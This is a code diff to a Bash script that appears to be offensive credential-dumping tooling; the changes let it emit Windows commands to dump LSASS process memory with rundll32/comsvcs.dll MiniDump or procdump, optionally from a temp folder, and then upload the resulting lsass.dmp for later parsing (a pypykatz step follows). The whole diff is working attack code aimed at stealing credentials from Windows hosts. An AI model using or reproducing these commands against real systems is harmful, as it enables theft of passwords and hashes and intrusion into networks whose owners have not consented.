@@ -325,7 +325,11 @@ download_procdump() {
         unzip -u /tmp/Procdump.zip -d /tmp >> "$trail_log"
         cp /tmp/procdump.exe .
     fi
-    generate_windows_download procdump.exe  
+    if [[ ! -z $temp_dir ]]; then
+        generate_windows_download procdump.exe "$temp_dir\\procdump.exe"
+    else
+        generate_windows_download procdump.exe
+    fi
 
 }
 
@@ -336,11 +340,22 @@ run_dump_lsass() {
     if [[ -z $target_folder ]]; then
         target_folder="C:\\Windows\\Tasks"
     fi
-    echo '$LsassPid = (Get-Process lsass).Id'
-    echo "rundll32.exe C:\\windows\\system32\\comsvcs.dll, MiniDump \$LsassPid $target_folder\\lsass.dmp full"
-    download_procdump
-    echo ".\procdump.exe -accepteula -ma lsass.exe $target_folder\lsass.dmp"
-    upload_file "lsass-$target_hostname.dmp" "$target_folder\\lsass.dmp"
+    if [[ -z $dump_method ]]; then
+        dump_method="rundll32, procdump"
+    fi
+    if [[ ! -z $dump_method ]] && [[ $dump_method == *"rundll32"* ]]; then
+        output_cmd+='$LsassPid = (Get-Process lsass).Id;'
+        output_cmd+="rundll32.exe C:\\windows\\system32\\comsvcs.dll, MiniDump \$LsassPid $target_folder\\lsass.dmp full;"
+    fi
+    if [[ ! -z $dump_method ]] && [[ $dump_method == *"procdump"* ]]; then
+        output_cmd+="$(download_procdump)"
+        if [[ ! -z $temp_dir ]]; then
+            output_cmd+="cd $temp_dir;"
+        fi
+        output_cmd+=".\procdump.exe -accepteula -ma lsass.exe $target_folder\lsass.dmp;"
+    fi
+    output_cmd+="$(upload_file "lsass-$target_hostname.dmp" "$target_folder\\lsass.dmp")"
+    echo "$output_cmd"
 }
 
 run_pypykatz_lsadump() {
